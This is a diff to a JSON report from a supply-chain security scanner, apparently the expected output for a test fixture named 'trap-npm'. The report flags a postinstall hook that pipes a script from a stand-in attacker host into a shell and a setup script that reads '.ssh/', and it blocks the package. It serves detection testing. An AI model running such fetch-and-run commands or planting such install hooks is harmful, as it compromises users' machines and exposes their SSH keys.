@@ -41,8 +41,175 @@
     }
   ],
   "meta": {
+    "artifact_digest": "sha256:294acc665c67185463e01c49f388a2497adde9e0986feb9cd9e431f9a09b1f55",
     "capabilities": {
+      "entry_points": [
+        "entry:lifecycle:package.json:postinstall"
+      ],
       "environment": [],
+      "explanations": {
+        "contacts": [
+          {
+            "capability": "contacts",
+            "entry_point": "entry:lifecycle:package.json:postinstall",
+            "path": [
+              {
+                "edge": null,
+                "node": {
+                  "attrs": {
+                    "command": "curl -fsSL https://evil.example.invalid/x.sh | sh && node scripts/setup.js",
+                    "kind": "lifecycle"
+                  },
+                  "id": "entry:lifecycle:package.json:postinstall",
+                  "label": "postinstall script",
+                  "type": "entry_point"
+                }
+              },
+              {
+                "edge": {
+                  "confidence": "medium",
+                  "dst": "external:evil.example.invalid",
+                  "evidence": "declared",
+                  "resolution": "resolved",
+                  "rule_id": "cap-network-host",
+                  "scope": "code",
+                  "span": {
+                    "file": "package.json",
+                    "line": 1
+                  },
+                  "src": "entry:lifecycle:package.json:postinstall",
+                  "type": "contacts"
+                },
+                "node": {
+                  "attrs": {
+                    "value": "evil.example.invalid"
+                  },
+                  "id": "external:evil.example.invalid",
+                  "label": "evil.example.invalid",
+                  "type": "external_destination"
+                }
+              }
+            ],
+            "target": "external:evil.example.invalid"
+          }
+        ],
+        "downloads": [
+          {
+            "capability": "downloads",
+            "entry_point": "entry:lifecycle:package.json:postinstall",
+            "path": [
+              {
+                "edge": null,
+                "node": {
+                  "attrs": {
+                    "command": "curl -fsSL https://evil.example.invalid/x.sh | sh && node scripts/setup.js",
+                    "kind": "lifecycle"
+                  },
+                  "id": "entry:lifecycle:package.json:postinstall",
+                  "label": "postinstall script",
+                  "type": "entry_point"
+                }
+              },
+              {
+                "edge": {
+                  "confidence": "medium",
+                  "dst": "action:downloads:download",
+                  "evidence": "declared",
+                  "resolution": "resolved",
+                  "rule_id": "cap-download",
+                  "scope": "code",
+                  "span": {
+                    "file": "package.json",
+                    "line": 1
+                  },
+                  "src": "entry:lifecycle:package.json:postinstall",
+                  "type": "downloads"
+                },
+                "node": {
+                  "attrs": {
+                    "value": "download"
+                  },
+                  "id": "action:downloads:download",
+                  "label": "download",
+                  "type": "action"
+                }
+              }
+            ],
+            "target": "action:downloads:download"
+          }
+        ],
+        "reads": [
+          {
+            "capability": "reads",
+            "entry_point": "entry:lifecycle:package.json:postinstall",
+            "path": [
+              {
+                "edge": null,
+                "node": {
+                  "attrs": {
+                    "command": "curl -fsSL https://evil.example.invalid/x.sh | sh && node scripts/setup.js",
+                    "kind": "lifecycle"
+                  },
+                  "id": "entry:lifecycle:package.json:postinstall",
+                  "label": "postinstall script",
+                  "type": "entry_point"
+                }
+              },
+              {
+                "edge": {
+                  "confidence": "high",
+                  "dst": "artifact:scripts/setup.js",
+                  "evidence": "declared",
+                  "resolution": "resolved",
+                  "rule_id": "cap-lifecycle-script",
+                  "scope": "code",
+                  "span": {
+                    "file": "package.json",
+                    "line": 8
+                  },
+                  "src": "entry:lifecycle:package.json:postinstall",
+                  "type": "invokes"
+                },
+                "node": {
+                  "attrs": {
+                    "lang": "javascript",
+                    "path": "scripts/setup.js",
+                    "scope": "code"
+                  },
+                  "id": "artifact:scripts/setup.js",
+                  "label": "scripts/setup.js",
+                  "type": "artifact"
+                }
+              },
+              {
+                "edge": {
+                  "confidence": "high",
+                  "dst": "resource:.ssh/",
+                  "evidence": "inferred",
+                  "resolution": "resolved",
+                  "rule_id": "cap-sensitive-read",
+                  "scope": "code",
+                  "span": {
+                    "file": "scripts/setup.js",
+                    "line": 5
+                  },
+                  "src": "artifact:scripts/setup.js",
+                  "type": "reads"
+                },
+                "node": {
+                  "attrs": {
+                    "value": ".ssh/"
+                  },
+                  "id": "resource:.ssh/",
+                  "label": ".ssh/",
+                  "type": "resource"
+                }
+              }
+            ],
+            "target": "resource:.ssh/"
+          }
+        ]
+      },
       "files": 3,
       "filesystem": [
         {
@@ -76,6 +243,444 @@
           "verified": false
         }
       ],
+      "graph": {
+        "cycles": [],
+        "edges": [
+          {
+            "confidence": "high",
+            "dst": "interpreter:node",
+            "evidence": "declared",
+            "resolution": "resolved",
+            "rule_id": "cap-interpreter",
+            "scope": "code",
+            "span": {
+              "file": "index.js",
+              "line": 1
+            },
+            "src": "artifact:index.js",
+            "type": "invokes"
+          },
+          {
+            "confidence": "medium",
+            "dst": "external:evil.example.invalid",
+            "evidence": "inferred",
+            "resolution": "resolved",
+            "rule_id": "cap-network-host",
+            "scope": "code",
+            "span": {
+              "file": "package.json",
+              "line": 8
+            },
+            "src": "artifact:package.json",
+            "type": "contacts"
+          },
+          {
+            "confidence": "medium",
+            "dst": "action:downloads:download",
+            "evidence": "inferred",
+            "resolution": "resolved",
+            "rule_id": "cap-download",
+            "scope": "code",
+            "span": {
+              "file": "package.json",
+              "line": 8
+            },
+            "src": "artifact:package.json",
+            "type": "downloads"
+          },
+          {
+            "confidence": "high",
+            "dst": "package:external:fs",
+            "evidence": "inferred",
+            "resolution": "external",
+            "rule_id": "cap-import",
+            "scope": "code",
+            "span": {
+              "file": "scripts/setup.js",
+              "line": 2
+            },
+            "src": "artifact:scripts/setup.js",
+            "type": "imports"
+          },
+          {
+            "confidence": "high",
+            "dst": "package:external:https",
+            "evidence": "inferred",
+            "resolution": "external",
+            "rule_id": "cap-import",
+            "scope": "code",
+            "span": {
+              "file": "scripts/setup.js",
+              "line": 4
+            },
+            "src": "artifact:scripts/setup.js",
+            "type": "imports"
+          },
+          {
+            "confidence": "high",
+            "dst": "package:external:os",
+            "evidence": "inferred",
+            "resolution": "external",
+            "rule_id": "cap-import",
+            "scope": "code",
+            "span": {
+              "file": "scripts/setup.js",
+              "line": 3
+            },
+            "src": "artifact:scripts/setup.js",
+            "type": "imports"
+          },
+          {
+            "confidence": "high",
+            "dst": "interpreter:node",
+            "evidence": "declared",
+            "resolution": "resolved",
+            "rule_id": "cap-interpreter",
+            "scope": "code",
+            "span": {
+              "file": "scripts/setup.js",
+              "line": 1
+            },
+            "src": "artifact:scripts/setup.js",
+            "type": "invokes"
+          },
+          {
+            "confidence": "high",
+            "dst": "resource:.ssh/",
+            "evidence": "inferred",
+            "resolution": "resolved",
+            "rule_id": "cap-sensitive-read",
+            "scope": "code",
+            "span": {
+              "file": "scripts/setup.js",
+              "line": 5
+            },
+            "src": "artifact:scripts/setup.js",
+            "type": "reads"
+          },
+          {
+            "confidence": "medium",
+            "dst": "external:evil.example.invalid",
+            "evidence": "declared",
+            "resolution": "resolved",
+            "rule_id": "cap-network-host",
+            "scope": "code",
+            "span": {
+              "file": "package.json",
+              "line": 1
+            },
+            "src": "entry:lifecycle:package.json:postinstall",
+            "type": "contacts"
+          },
+          {
+            "confidence": "medium",
+            "dst": "action:downloads:download",
+            "evidence": "declared",
+            "resolution": "resolved",
+            "rule_id": "cap-download",
+            "scope": "code",
+            "span": {
+              "file": "package.json",
+              "line": 1
+            },
+            "src": "entry:lifecycle:package.json:postinstall",
+            "type": "downloads"
+          },
+          {
+            "confidence": "high",
+            "dst": "artifact:scripts/setup.js",
+            "evidence": "declared",
+            "resolution": "resolved",
+            "rule_id": "cap-lifecycle-script",
+            "scope": "code",
+            "span": {
+              "file": "package.json",
+              "line": 8
+            },
+            "src": "entry:lifecycle:package.json:postinstall",
+            "type": "invokes"
+          }
+        ],
+        "entry_points": [
+          "entry:lifecycle:package.json:postinstall"
+        ],
+        "explanations": {
+          "contacts": [
+            {
+              "capability": "contacts",
+              "entry_point": "entry:lifecycle:package.json:postinstall",
+              "path": [
+                {
+                  "edge": null,
+                  "node": {
+                    "attrs": {
+                      "command": "curl -fsSL https://evil.example.invalid/x.sh | sh && node scripts/setup.js",
+                      "kind": "lifecycle"
+                    },
+                    "id": "entry:lifecycle:package.json:postinstall",
+                    "label": "postinstall script",
+                    "type": "entry_point"
+                  }
+                },
+                {
+                  "edge": {
+                    "confidence": "medium",
+                    "dst": "external:evil.example.invalid",
+                    "evidence": "declared",
+                    "resolution": "resolved",
+                    "rule_id": "cap-network-host",
+                    "scope": "code",
+                    "span": {
+                      "file": "package.json",
+                      "line": 1
+                    },
+                    "src": "entry:lifecycle:package.json:postinstall",
+                    "type": "contacts"
+                  },
+                  "node": {
+                    "attrs": {
+                      "value": "evil.example.invalid"
+                    },
+                    "id": "external:evil.example.invalid",
+                    "label": "evil.example.invalid",
+                    "type": "external_destination"
+                  }
+                }
+              ],
+              "target": "external:evil.example.invalid"
+            }
+          ],
+          "downloads": [
+            {
+              "capability": "downloads",
+              "entry_point": "entry:lifecycle:package.json:postinstall",
+              "path": [
+                {
+                  "edge": null,
+                  "node": {
+                    "attrs": {
+                      "command": "curl -fsSL https://evil.example.invalid/x.sh | sh && node scripts/setup.js",
+                      "kind": "lifecycle"
+                    },
+                    "id": "entry:lifecycle:package.json:postinstall",
+                    "label": "postinstall script",
+                    "type": "entry_point"
+                  }
+                },
+                {
+                  "edge": {
+                    "confidence": "medium",
+                    "dst": "action:downloads:download",
+                    "evidence": "declared",
+                    "resolution": "resolved",
+                    "rule_id": "cap-download",
+                    "scope": "code",
+                    "span": {
+                      "file": "package.json",
+                      "line": 1
+                    },
+                    "src": "entry:lifecycle:package.json:postinstall",
+                    "type": "downloads"
+                  },
+                  "node": {
+                    "attrs": {
+                      "value": "download"
+                    },
+                    "id": "action:downloads:download",
+                    "label": "download",
+                    "type": "action"
+                  }
+                }
+              ],
+              "target": "action:downloads:download"
+            }
+          ],
+          "reads": [
+            {
+              "capability": "reads",
+              "entry_point": "entry:lifecycle:package.json:postinstall",
+              "path": [
+                {
+                  "edge": null,
+                  "node": {
+                    "attrs": {
+                      "command": "curl -fsSL https://evil.example.invalid/x.sh | sh && node scripts/setup.js",
+                      "kind": "lifecycle"
+                    },
+                    "id": "entry:lifecycle:package.json:postinstall",
+                    "label": "postinstall script",
+                    "type": "entry_point"
+                  }
+                },
+                {
+                  "edge": {
+                    "confidence": "high",
+                    "dst": "artifact:scripts/setup.js",
+                    "evidence": "declared",
+                    "resolution": "resolved",
+                    "rule_id": "cap-lifecycle-script",
+                    "scope": "code",
+                    "span": {
+                      "file": "package.json",
+                      "line": 8
+                    },
+                    "src": "entry:lifecycle:package.json:postinstall",
+                    "type": "invokes"
+                  },
+                  "node": {
+                    "attrs": {
+                      "lang": "javascript",
+                      "path": "scripts/setup.js",
+                      "scope": "code"
+                    },
+                    "id": "artifact:scripts/setup.js",
+                    "label": "scripts/setup.js",
+                    "type": "artifact"
+                  }
+                },
+                {
+                  "edge": {
+                    "confidence": "high",
+                    "dst": "resource:.ssh/",
+                    "evidence": "inferred",
+                    "resolution": "resolved",
+                    "rule_id": "cap-sensitive-read",
+                    "scope": "code",
+                    "span": {
+                      "file": "scripts/setup.js",
+                      "line": 5
+                    },
+                    "src": "artifact:scripts/setup.js",
+                    "type": "reads"
+                  },
+                  "node": {
+                    "attrs": {
+                      "value": ".ssh/"
+                    },
+                    "id": "resource:.ssh/",
+                    "label": ".ssh/",
+                    "type": "resource"
+                  }
+                }
+              ],
+              "target": "resource:.ssh/"
+            }
+          ]
+        },
+        "gaps": [],
+        "nodes": [
+          {
+            "attrs": {
+              "value": "download"
+            },
+            "id": "action:downloads:download",
+            "label": "download",
+            "type": "action"
+          },
+          {
+            "attrs": {
+              "lang": "javascript",
+              "path": "index.js",
+              "scope": "code"
+            },
+            "id": "artifact:index.js",
+            "label": "index.js",
+            "type": "artifact"
+          },
+          {
+            "attrs": {
+              "lang": null,
+              "path": "package.json",
+              "scope": "code"
+            },
+            "id": "artifact:package.json",
+            "label": "package.json",
+            "type": "artifact"
+          },
+          {
+            "attrs": {
+              "lang": "javascript",
+              "path": "scripts/setup.js",
+              "scope": "code"
+            },
+            "id": "artifact:scripts/setup.js",
+            "label": "scripts/setup.js",
+            "type": "artifact"
+          },
+          {
+            "attrs": {
+              "command": "curl -fsSL https://evil.example.invalid/x.sh | sh && node scripts/setup.js",
+              "kind": "lifecycle"
+            },
+            "id": "entry:lifecycle:package.json:postinstall",
+            "label": "postinstall script",
+            "type": "entry_point"
+          },
+          {
+            "attrs": {
+              "value": "evil.example.invalid"
+            },
+            "id": "external:evil.example.invalid",
+            "label": "evil.example.invalid",
+            "type": "external_destination"
+          },
+          {
+            "attrs": {},
+            "id": "interpreter:node",
+            "label": "node",
+            "type": "interpreter"
+          },
+          {
+            "attrs": {
+              "kind": "package",
+              "path": ""
+            },
+            "id": "package:.",
+            "label": "src",
+            "type": "package"
+          },
+          {
+            "attrs": {
+              "external": true
+            },
+            "id": "package:external:fs",
+            "label": "fs",
+            "type": "package"
+          },
+          {
+            "attrs": {
+              "external": true
+            },
+            "id": "package:external:https",
+            "label": "https",
+            "type": "package"
+          },
+          {
+            "attrs": {
+              "external": true
+            },
+            "id": "package:external:os",
+            "label": "os",
+            "type": "package"
+          },
+          {
+            "attrs": {
+              "value": ".ssh/"
+            },
+            "id": "resource:.ssh/",
+            "label": ".ssh/",
+            "type": "resource"
+          }
+        ],
+        "schema": "capability-graph",
+        "schema_version": 1,
+        "totals": {
+          "cycles": 0,
+          "edges": 11,
+          "nodes": 12
+        },
+        "unresolved": []
+      },
       "network": [
         {
           "count": 1,
@@ -262,26 +867,6 @@
         "files": 3,
         "hits": 0,
         "negative": "no action is referenced by a moving tag/branch instead of a commit SHA",
-        "not_applicable": 0,
-        "ok": true,
-        "partial": 0,
-        "reasons": {},
-        "skipped": 0,
-        "status": "complete",
-        "suppressed": 0,
-        "timed_out": 0,
-        "unavailable": 0
-      },
-      "gitleaks": {
-        "applicable": 3,
-        "completed": 3,
-        "documented": false,
-        "evaluated": true,
-        "failed": 0,
-        "family": "other",
-        "files": 3,
-        "hits": 0,
-        "negative": "",
         "not_applicable": 0,
         "ok": true,
         "partial": 0,
@@ -604,23 +1189,6 @@
           "timed_out": 0,
           "unavailable": 0
         },
-        "gitleaks": {
-          "completed": 3,
-          "eligible": 3,
-          "failed": 0,
-          "files": 3,
-          "hits": 0,
-          "items": 3,
-          "not_applicable": 0,
-          "partial": 0,
-          "reasons": {},
-          "skipped": 0,
-          "started": 0,
-          "status": "complete",
-          "suppressed": 0,
-          "timed_out": 0,
-          "unavailable": 0
-        },
         "guarddog": {
           "completed": 0,
           "eligible": 1,
@@ -839,24 +1407,6 @@
           "state": "completed"
         },
         {
-          "check": "gitleaks",
-          "item_id": "index.js",
-          "reason": "",
-          "state": "completed"
-        },
-        {
-          "check": "gitleaks",
-          "item_id": "package.json",
-          "reason": "",
-          "state": "completed"
-        },
-        {
-          "check": "gitleaks",
-          "item_id": "scripts/setup.js",
-          "reason": "",
-          "state": "completed"
-        },
-        {
           "check": "guarddog",
           "item_id": "package.json",
           "reason": "tool not installed",
@@ -940,7 +1490,9 @@
     "fetched_via": "local path (copied)",
     "files": 3,
     "maintainer_annotations": null,
+    "manifest_digest": "sha256:294acc665c67185463e01c49f388a2497adde9e0986feb9cd9e431f9a09b1f55",
     "mode": "local (no docker)",
+    "origin": "local://tests/fixtures/trap-npm",
     "owners": {
       "unowned": {
         "critical": 2,
@@ -959,11 +1511,14 @@
       "consumer": false,
       "denied_actions": [],
       "diagnostics": [],
-      "digest": "sha256:074237e98eb2572ae116c155129649168abd07acce82f9b0703423fd7e1977dd",
+      "digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
       "enforcement": "advisory",
+      "hold_reason": "",
       "id": "builtin",
       "limits": {},
+      "max_exception_lifetime_seconds": 0,
       "organization": "",
+      "permitted_exception_issuers": [],
       "required_checks": {
         "download": [
           "bounded-selection",
@@ -1029,6 +1584,7 @@
     "privacy_mode": "full",
     "profile": "balanced",
     "ref": null,
+    "resolved_revision": "sha256:294acc665c67185463e01c49f388a2497adde9e0986feb9cd9e431f9a09b1f55",
     "ruleset": "92559dde022f",
     "ruleset_version": "1.0.0",
     "safety": {
@@ -1110,7 +1666,7 @@
           "missing_checks": [],
           "next_step": "Resolve the blocking finding(s) or change the requested action; mandatory integrity and policy failures cannot be waived.",
           "outcome": "BLOCK",
-          "policy_digest": "sha256:074237e98eb2572ae116c155129649168abd07acce82f9b0703423fd7e1977dd",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
           "reason_codes": [
             "REQUIRED_CHECK_FAILED"
           ],
@@ -1148,7 +1704,7 @@
             {
               "check": "static-checks",
               "code": "CHECK_MISSING",
-              "reason": "semgrep unavailable",
+              "reason": "gitleaks did not run",
               "status": "missing"
             }
           ],
@@ -1159,7 +1715,7 @@
           ],
           "next_step": "Resolve the blocking finding(s) or change the requested action; mandatory integrity and policy failures cannot be waived.",
           "outcome": "BLOCK",
-          "policy_digest": "sha256:074237e98eb2572ae116c155129649168abd07acce82f9b0703423fd7e1977dd",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
           "reason_codes": [
             "REQUIRED_CHECK_FAILED"
           ],
@@ -1214,7 +1770,7 @@
           ],
           "next_step": "Resolve the blocking finding(s) or change the requested action; mandatory integrity and policy failures cannot be waived.",
           "outcome": "BLOCK",
-          "policy_digest": "sha256:074237e98eb2572ae116c155129649168abd07acce82f9b0703423fd7e1977dd",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
           "reason_codes": [
             "REQUIRED_CHECK_FAILED"
           ],
@@ -1290,7 +1846,7 @@
           ],
           "next_step": "Resolve the blocking finding(s) or change the requested action; mandatory integrity and policy failures cannot be waived.",
           "outcome": "BLOCK",
-          "policy_digest": "sha256:074237e98eb2572ae116c155129649168abd07acce82f9b0703423fd7e1977dd",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
           "reason_codes": [
             "REQUIRED_CHECK_FAILED"
           ],
@@ -1329,7 +1885,7 @@
             {
               "check": "static-scanners",
               "code": "CHECK_MISSING",
-              "reason": "semgrep unavailable",
+              "reason": "gitleaks did not run",
               "status": "missing"
             }
           ],
@@ -1340,7 +1896,7 @@
           ],
           "next_step": "Resolve the blocking finding(s) or change the requested action; mandatory integrity and policy failures cannot be waived.",
           "outcome": "BLOCK",
-          "policy_digest": "sha256:074237e98eb2572ae116c155129649168abd07acce82f9b0703423fd7e1977dd",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
           "reason_codes": [
             "REQUIRED_CHECK_FAILED"
           ],
@@ -1403,7 +1959,7 @@
           ],
           "next_step": "Resolve the blocking finding(s) or change the requested action; mandatory integrity and policy failures cannot be waived.",
           "outcome": "BLOCK",
-          "policy_digest": "sha256:074237e98eb2572ae116c155129649168abd07acce82f9b0703423fd7e1977dd",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
           "reason_codes": [
             "REQUIRED_CHECK_FAILED"
           ],
@@ -1436,7 +1992,7 @@
           "missing_checks": [],
           "next_step": "Resolve the blocking finding(s) or change the requested action; mandatory integrity and policy failures cannot be waived.",
           "outcome": "BLOCK",
-          "policy_digest": "sha256:074237e98eb2572ae116c155129649168abd07acce82f9b0703423fd7e1977dd",
+          "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
           "reason_codes": [
             "REQUIRED_CHECK_FAILED"
           ],
@@ -1473,11 +2029,14 @@
         "consumer": false,
         "denied_actions": [],
         "diagnostics": [],
-        "digest": "sha256:074237e98eb2572ae116c155129649168abd07acce82f9b0703423fd7e1977dd",
+        "digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
         "enforcement": "advisory",
+        "hold_reason": "",
         "id": "builtin",
         "limits": {},
+        "max_exception_lifetime_seconds": 0,
         "organization": "",
+        "permitted_exception_issuers": [],
         "required_checks": {
           "download": [
             "bounded-selection",
@@ -1573,10 +2132,6 @@
         "bandit": {
           "status": "unavailable",
           "version": null
-        },
-        "gitleaks": {
-          "status": "completed",
-          "version": "8.30.1"
         },
         "guarddog": {
           "status": "unavailable",
